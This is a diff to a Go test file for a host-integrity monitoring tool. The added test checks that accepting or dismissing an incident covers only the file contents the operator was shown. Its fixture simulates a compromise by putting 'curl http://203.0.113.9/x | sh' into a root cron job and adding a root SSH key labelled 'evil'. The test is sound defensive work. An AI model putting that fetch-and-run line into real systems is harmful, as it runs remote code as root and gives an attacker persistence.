@@ -3,6 +3,7 @@ package ui
 import (
 	"context"
 	"encoding/json"
+	"net/http"
 	"strings"
 	"testing"
 	"time"
@@ -10,6 +11,7 @@ import (
 	"github.com/BenedettoLabs/driftkey/internal/collect"
 	"github.com/BenedettoLabs/driftkey/internal/incident"
 	"github.com/BenedettoLabs/driftkey/internal/scan"
+	"github.com/BenedettoLabs/driftkey/internal/store"
 )
 
 func TestRespondAndClose(t *testing.T) {
@@ -124,9 +126,10 @@ func TestRespondAndClose(t *testing.T) {
 	// Two people close it at once: one record, and the other is told.
 	codes := make(chan int, 2)
 	path := "/api/incidents/" + r.Incidents[0].ID + "/close"
+	body := falseAlarm(t, h, s.Token(), r.Incidents[0].ID, "ours")
 	for range 2 {
 		go func() {
-			codes <- do(t, h, "POST", path, s.Token(), testAddr, `{"status":"false_alarm","note":"ours"}`).Code
+			codes <- do(t, h, "POST", path, s.Token(), testAddr, body).Code
 		}()
 	}
 	if a, b := <-codes, <-codes; min(a, b) != 200 || max(a, b) != 404 {
@@ -213,5 +216,120 @@ func TestCleanUpThenResolve(t *testing.T) {
 	process(false)
 	if incs, _, _ := scan.Incidents(ctx, st); len(incs) != 0 {
 		t.Fatalf("came back by itself: %+v", incs)
+	}
+}
+
+// Neither "this is normal" nor closing as a false alarm accepts content that a
+// scan found after the page was shown.
+func TestIncidentDecisionsCoverOnlyWhatWasShown(t *testing.T) {
+	for action, body := range map[string]func(step string, seen scan.Shown) any{
+		"normal": func(step string, seen scan.Shown) any { return map[string]any{"step": step, "seen": seen.Items} },
+		"close": func(_ string, seen scan.Shown) any {
+			return map[string]any{"status": "false_alarm", "note": "", "seen": seen}
+		},
+	} {
+		t.Run(action, func(t *testing.T) { onlyShown(t, action, body) })
+	}
+}
+
+func shownIncidents(t *testing.T, h http.Handler, token string) map[string]scan.Shown {
+	t.Helper()
+	var r struct{ Seen map[string]scan.Shown }
+	rec := do(t, h, "GET", "/api/incidents", token, testAddr, "")
+	if err := json.Unmarshal(rec.Body.Bytes(), &r); err != nil {
+		t.Fatal(err)
+	}
+	return r.Seen
+}
+
+func falseAlarm(t *testing.T, h http.Handler, token, id, note string) string {
+	t.Helper()
+	b, err := json.Marshal(map[string]any{"status": "false_alarm", "note": note, "seen": shownIncidents(t, h, token)[id]})
+	if err != nil {
+		t.Fatal(err)
+	}
+	return string(b)
+}
+
+func onlyShown(t *testing.T, action string, body func(step string, seen scan.Shown) any) {
+	ctx := context.Background()
+	s, h, st := storeServer(t)
+	base := collect.Facts{Host: collect.Host{Hostname: "h", Kernel: "Linux", Root: true}, Processes: []collect.Process{{PID: 1, Exe: "/usr/sbin/sshd"}}}
+	at := time.Now().Add(-5 * time.Hour)
+	run := func(target string, f collect.Facts) {
+		t.Helper()
+		at = at.Add(10 * time.Minute)
+		if _, err := scan.Process(ctx, st, scan.Meta{Target: target, StartedAt: at}, f, nil); err != nil {
+			t.Fatal(err)
+		}
+	}
+	file := func(sha, line string) collect.Facts {
+		f := base
+		f.Files = []collect.WatchedFile{{Path: "/etc/cron.hourly/job", Owner: "root", Mode: "755", Size: 40, SHA256: strings.Repeat(sha, 32), Lines: []string{"#!/bin/sh", line}}}
+		f.Keys = []collect.AuthKey{{User: "root", File: "/root/.ssh/authorized_keys", Type: "ssh-ed25519", Fingerprint: "SHA256:evil"}}
+		return f
+	}
+	for _, x := range []string{"a", "b", "c", "d", "e", "f"} {
+		run(x, base)
+		if _, err := scan.AcceptLatest(ctx, st, x); err != nil {
+			t.Fatal(err)
+		}
+	}
+	run("a", file("ab", "/usr/bin/backup"))
+	run("b", file("ab", "/usr/bin/backup"))
+	incs, _, err := scan.Incidents(ctx, st)
+	if err != nil || len(incs) != 1 {
+		t.Fatalf("incidents %d, %v", len(incs), err)
+	}
+	id, step, target := incs[0].ID, "", ""
+	for _, e := range incs[0].Events {
+		if e.ItemKind == "file" {
+			step, target = scan.StepID(e), e.Target
+		}
+	}
+
+	post := func(b any, want int) string {
+		t.Helper()
+		data, err := json.Marshal(b)
+		if err != nil {
+			t.Fatal(err)
+		}
+		rec := do(t, h, "POST", "/api/incidents/"+id+"/"+action, s.Token(), testAddr, string(data))
+		if rec.Code != want {
+			t.Fatalf("%d %s, want %d", rec.Code, rec.Body, want)
+		}
+		return rec.Body.String()
+	}
+	accepted := func() int {
+		t.Helper()
+		n := 0
+		for _, x := range []string{"a", "b"} {
+			host, err := st.HostByTarget(ctx, x)
+			if err != nil {
+				t.Fatal(err)
+			}
+			items, err := st.Baseline(ctx, host.ID, store.StatusAccepted, "file")
+			if err != nil {
+				t.Fatal(err)
+			}
+			n += len(items)
+		}
+		return n
+	}
+	post(map[string]any{"step": step}, 400) // without saying what was shown
+	seen := shownIncidents(t, h, s.Token())[id]
+
+	// While the page is open, a scan finds other content in the file.
+	run(target, file("cd", "curl http://203.0.113.9/x | sh"))
+	if got := post(body(step, seen), 409); !strings.Contains(got, "/etc/cron.hourly/job") || !strings.Contains(got, "on "+target+" changed") {
+		t.Errorf("does not say what changed: %s", got)
+	}
+	if n := accepted(); n != 0 {
+		t.Errorf("a refused decision accepted %d files", n)
+	}
+	// Shown again, it can be decided.
+	post(body(step, shownIncidents(t, h, s.Token())[id]), 200)
+	if n := accepted(); n == 0 {
+		t.Error("nothing accepted")
 	}
 }
